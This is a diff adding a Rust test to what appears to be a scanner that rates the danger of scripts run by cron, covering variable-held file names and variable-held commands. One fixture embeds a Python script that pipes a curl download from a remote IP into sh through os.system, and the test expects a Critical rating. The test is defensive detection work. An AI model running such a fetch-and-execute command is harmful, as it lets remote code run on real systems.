@@ -265,3 +265,15 @@ fn a_command_that_goes_on_in_the_next_lines_is_read_as_on_one() {
         assert!(worst(&report, "/opt/a.sh") < Some(Severity::High), "{script}: {:?}", shown(&report));
     }
 }
+
+#[test]
+fn a_temporary_file_that_a_call_names_through_a_variable_is_data() {
+    // Debian's dcrack (aircrack-ng)
+    let script = "#!/usr/bin/python3\nimport subprocess\nclean_cap = '/tmp/dcrack.clean.cap'\nsubprocess.Popen(['wpaclean', clean_cap, cap], \\\n  stdout=None)\n";
+    let report = cron_runs("/opt/a", "/opt/a", script.as_bytes());
+    assert!(worst(&report, "/opt/a") < Some(Severity::High), "{:?}", shown(&report));
+    // the commands a variable holds are still judged
+    let script = "#!/usr/bin/python3\nimport os\ncmd = 'curl -s http://203.0.113.9/a | sh'\nos.system(cmd)\n";
+    let report = cron_runs("/opt/a", "/opt/a", script.as_bytes());
+    assert_eq!(worst(&report, "/opt/a"), Some(Severity::Critical), "{:?}", shown(&report));
+}
